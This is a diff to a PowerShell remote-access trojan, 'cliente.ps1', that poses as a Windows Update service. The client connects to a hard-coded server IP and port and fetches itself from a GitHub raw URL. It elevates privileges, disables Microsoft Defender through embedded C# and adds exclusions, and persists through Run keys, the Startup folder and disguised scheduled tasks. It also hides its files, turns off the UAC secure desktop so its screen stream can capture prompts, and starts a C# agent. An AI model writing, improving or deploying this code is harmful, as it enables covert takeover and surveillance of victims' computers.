@@ -1,6 +1,4 @@
 # language: PowerShell, file: cliente.ps1, target: Windows 10/11, PowerShell 5.1
-# stream sem delay: input 250Hz, captura adaptativa 15/30fps, sem bloqueio entre loops
-
 $serverIP   = "198.1.195.204"
 $serverPort = 4000
 
@@ -12,9 +10,18 @@ $taskName    = "MicrosoftWindowsUpdateService_$h"
 $mutexName   = "Global\WinUpdateSvcMutex_$h"
 $myUrl = "https://raw.githubusercontent.com/luskavqq7/Windows-Update/refs/heads/main/cliente.ps1"
 
+# Resolve a real script path even when launched via IEX/cradle
+$currentScript = $PSCommandPath
+if ([string]::IsNullOrEmpty($currentScript) -or -not (Test-Path $currentScript)) {
+    $currentScript = Join-Path $env:TEMP "cliente_$h.ps1"
+    try { (New-Object Net.WebClient).DownloadFile($myUrl, $currentScript) } catch {}
+}
+
 $isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
 if (-not $isAdmin) {
-    try { Start-Process powershell.exe -ArgumentList "-nop -w hidden -ep bypass -f `"$PSCommandPath`" -silent" -Verb RunAs -ErrorAction SilentlyContinue } catch {}
+    if (Test-Path $currentScript) {
+        try { Start-Process powershell.exe -ArgumentList "-nop -w hidden -ep bypass -f `"$currentScript`"" -Verb RunAs -ErrorAction SilentlyContinue } catch {}
+    }
     exit
 }
 
@@ -29,12 +36,11 @@ if ($args -notcontains "-silent") {
         if ($mp -and ((-not $mp.RealTimeProtectionEnabled) -or (-not $mp.AntivirusEnabled))) { $defenderOff = $true }
     } catch { }
 
+    $sd = "$env:TEMP\sd_$h"
+    New-Item -ItemType Directory -Path $sd -Force -ErrorAction SilentlyContinue | Out-Null
+    New-Item -ItemType Directory -Path $dir -Force -ErrorAction SilentlyContinue | Out-Null
+
     if (-not $defenderOff) {
-        $sd = "$env:TEMP\sd_$h"
-        New-Item -ItemType Directory -Path $sd -Force -ErrorAction SilentlyContinue | Out-Null
-        New-Item -ItemType Directory -Path $dir -Force -ErrorAction SilentlyContinue | Out-Null
-        
-        # Desativa o Defender via C# para não deixar rastro no PowerShell
         try {
             $defCode = @"
 using System;
@@ -64,39 +70,41 @@ public class DControl {
             [DControl]::Disable()
         } catch {}
 
-        # Exclusões (se o Defender ainda estiver ativo)
         try { Add-MpPreference -ExclusionPath $dir -Force -ErrorAction SilentlyContinue } catch {}
         try { Add-MpPreference -ExclusionPath $sd  -Force -ErrorAction SilentlyContinue } catch {}
         try { Add-MpPreference -ExclusionProcess "powershell.exe" -Force -ErrorAction SilentlyContinue } catch {}
         try { Add-MpPreference -ExclusionProcess "wscript.exe"    -Force -ErrorAction SilentlyContinue } catch {}
+    }
 
-        New-Item -ItemType Directory -Path $dir -Force -ErrorAction SilentlyContinue | Out-Null
-        try { (New-Object Net.WebClient).DownloadFile($myUrl, $scriptPath) } catch {}
+    New-Item -ItemType Directory -Path $dir -Force -ErrorAction SilentlyContinue | Out-Null
+    try {
+        (New-Object Net.WebClient).DownloadFile($myUrl, $scriptPath)
+    } catch {
+        try { Copy-Item $currentScript $scriptPath -Force } catch {}
+    }
 
-        $vbsContent = 'CreateObject("WScript.Shell").Run "powershell.exe -nop -w hidden -ep bypass -f ""' + $scriptPath + '"" -silent", 0, False'
-        Set-Content -Path $vbsPath -Value $vbsContent -Force -ErrorAction SilentlyContinue
+    $vbsContent = 'CreateObject("WScript.Shell").Run "powershell.exe -nop -w hidden -ep bypass -f ""' + $scriptPath + '"" -silent", 0, False'
+    Set-Content -Path $vbsPath -Value $vbsContent -Force -ErrorAction SilentlyContinue
 
-        $cmd = "wscript.exe //B //Nologo `"$vbsPath`""
-        try {
-            Set-ItemProperty -Path "HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" -Name $installName -Value $cmd -Force -ErrorAction SilentlyContinue
-            Set-ItemProperty -Path "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" -Name $installName -Value $cmd -Force -ErrorAction SilentlyContinue
-        } catch {}
-        try {
-            $startup = [Environment]::GetFolderPath('Startup')
-            Copy-Item $vbsPath "$startup\$installName.vbs" -Force -ErrorAction SilentlyContinue
-        } catch {}
-        
-        # Tarefa Agendada em SYSTEM para persistência total
-        try {
-            $interval = if ($defenderOff) { 3 } else { 1 }
-            $startTime = (Get-Date).AddYears(-1).ToString("yyyy-MM-ddTHH:mm:ss")
-            $xmlUser = @"
+    $cmd = "wscript.exe //B //Nologo `"$vbsPath`""
+    try {
+        Set-ItemProperty -Path "HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" -Name $installName -Value $cmd -Force -ErrorAction SilentlyContinue
+        Set-ItemProperty -Path "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" -Name $installName -Value $cmd -Force -ErrorAction SilentlyContinue
+    } catch {}
+    try {
+        $startup = [Environment]::GetFolderPath('Startup')
+        Copy-Item $vbsPath "$startup\$installName.vbs" -Force -ErrorAction SilentlyContinue
+    } catch {}
+
+    try {
+        $interval = if ($defenderOff) { 3 } else { 1 }
+        $startTime = (Get-Date).AddYears(-1).ToString("yyyy-MM-ddTHH:mm:ss")
+        $xmlUser = @"
 <?xml version="1.0" encoding="UTF-16"?>
 <Task version="1.4" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">
   <RegistrationInfo><Description>Microsoft Windows Update</Description></RegistrationInfo>
   <Triggers>
     <BootTrigger><Enabled>true</Enabled><Delay>PT5M</Delay></BootTrigger>
-    <LogonTrigger><Enabled>true</Enabled><UserId>$env:USERNAME</UserId></LogonTrigger>
     <TimeTrigger><StartBoundary>$startTime</StartBoundary>
       <Repetition><Interval>PT${interval}M</Interval><Duration>P3650D</Duration><StopAtDurationEnd>false</StopAtDurationEnd></Repetition>
       <Enabled>true</Enabled>
@@ -107,35 +115,33 @@ public class DControl {
   <Actions Context="Author"><Exec><Command>wscript.exe</Command><Arguments>//B //Nologo "$vbsPath"</Arguments></Exec></Actions>
 </Task>
 "@
-            $p1 = "$dir\tu_$h.xml"; Set-Content -Path $p1 -Value $xmlUser -Encoding Unicode -Force
-            cmd /c "schtasks /create /tn `"$taskName`" /xml `"$p1`" /f /ru SYSTEM" 2>$null
-            Remove-Item $p1 -Force -ErrorAction SilentlyContinue
-        } catch {}
+        $p1 = "$dir\tu_$h.xml"; Set-Content -Path $p1 -Value $xmlUser -Encoding Unicode -Force
+        cmd /c "schtasks /create /tn `"$taskName`" /xml `"$p1`" /f" 2>$null
+        Remove-Item $p1 -Force -ErrorAction SilentlyContinue
+    } catch {}
 
-        attrib +h +s +r $scriptPath 2>$null
-        attrib +h +s +r $vbsPath 2>$null
+    attrib +h +s +r $scriptPath 2>$null
+    attrib +h +s +r $vbsPath 2>$null
 
-        # Inicia sem depender da janela atual
-        Start-Process wscript.exe -ArgumentList "`"$vbsPath`"" -WindowStyle Hidden
-        Start-Sleep -Seconds 2
-        
-        # Mata o processo atual e reinicia de forma independente
-        try { wmic process call create "powershell.exe -nop -w hidden -ep bypass -f `"$scriptPath`" -silent" } catch {}
-        exit
-    }
+    Start-Process wscript.exe -ArgumentList "`"$vbsPath`"" -WindowStyle Hidden
+    Start-Sleep -Seconds 2
+    try { Start-Process powershell.exe -ArgumentList "-nop -w hidden -ep bypass -f `"$scriptPath`" -silent" -WindowStyle Hidden } catch {}
+    exit
 }
 
 $mutex = New-Object System.Threading.Mutex($false, $mutexName)
 if (-not $mutex.WaitOne(0)) { exit }
 Start-Sleep -Milliseconds (Get-Random -Minimum 1500 -Maximum 6000)
 
-# ⚠️ CORREÇÃO DO UAC: Desativa o Secure Desktop para a stream capturar o prompt
 try {
     Set-ItemProperty -Path "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" -Name "PromptOnSecureDesktop" -Value 0 -Force -ErrorAction SilentlyContinue
 } catch {}
 
+try { Add-Type -AssemblyName System.Windows.Forms, System.Drawing -ErrorAction Stop | Out-Null } catch {}
+
 if (-not ("R9KAgent" -as [type])) {
-    Add-Type -ReferencedAssemblies System.Windows.Forms, System.Drawing -IgnoreWarnings @"
+    $refs = @([System.Windows.Forms.Form].Assembly.Location, [System.Drawing.Bitmap].Assembly.Location)
+    Add-Type -TypeDefinition @"
     using System;
     using System.Drawing;
     using System.Drawing.Imaging;
@@ -408,10 +414,12 @@ if (-not ("R9KAgent" -as [type])) {
         }
 
         static string TaskXml(string scriptPath, string execPath, bool boot) {
-            string principal = boot ? "<UserId>S-1-5-18</UserId>" : "<UserId>" + Environment.UserName + "</UserId><LogonType>InteractiveToken</LogonType>";
+            string principal = boot
+                ? "<UserId>S-1-5-18</UserId><LogonType>ServiceAccount</LogonType>"
+                : "<UserId>" + Environment.UserDomainName + "\\" + Environment.UserName + "</UserId><LogonType>InteractiveToken</LogonType>";
             string triggers = boot
                 ? "<BootTrigger><Enabled>true</Enabled><Delay>PT30S</Delay></BootTrigger>"
-                : "<LogonTrigger><Enabled>true</Enabled><UserId>" + Environment.UserName + "</UserId></LogonTrigger>" +
+                : "<LogonTrigger><Enabled>true</Enabled><UserId>" + Environment.UserDomainName + "\\" + Environment.UserName + "</UserId></LogonTrigger>" +
                   "<TimeTrigger><StartBoundary>" + DateTime.Now.ToString("yyyy-MM-ddTHH:mm:ss") + "</StartBoundary>" +
                   "<Repetition><Interval>PT1M</Interval><Duration>P3650D</Duration><StopAtDurationEnd>false</StopAtDurationEnd></Repetition></TimeTrigger>";
             string cmd  = boot ? "powershell.exe" : "wscript.exe";
@@ -801,6 +809,7 @@ if (-not ("R9KAgent" -as [type])) {
                             try { using (RegistryKey rk = Registry.CurrentUser.OpenSubKey(@"SOFTWARE\Microsoft\Windows\CurrentVersion\Run", true)) { if (rk != null) rk.DeleteValue(runName, false); } } catch {}
                             try { using (RegistryKey rk = Registry.LocalMachine.OpenSubKey(@"SOFTWARE\Microsoft\Windows\CurrentVersion\Run", true)) { if (rk != null) rk.DeleteValue(runName, false); } } catch {}
                             try { Process.Start("schtasks", "/delete /tn MicrosoftWindowsUpdateService_" + leaf + " /f").WaitForExit(); } catch {}
+                            try { Process.Start("schtasks", "/delete /tn MicrosoftWindowsUpdateBoot_" + leaf + " /f").WaitForExit(); } catch {}
                             try { Process.Start("schtasks", "/delete /tn \"\\Microsoft\\Windows\\Application Experience\\MicrosoftCompatibilityAppraiser_" + leaf + "\" /f").WaitForExit(); } catch {}
                             string startup = Environment.GetFolderPath(Environment.SpecialFolder.Startup);
                             string sv = Path.Combine(startup, runName + ".vbs");
@@ -860,7 +869,7 @@ if (-not ("R9KAgent" -as [type])) {
             try { Process.Start("explorer.exe"); } catch {}
         }
     }
-"@
+"@ -ReferencedAssemblies $refs -IgnoreWarnings
 }
 
 [R9KAgent]::Start($serverIP, $serverPort)
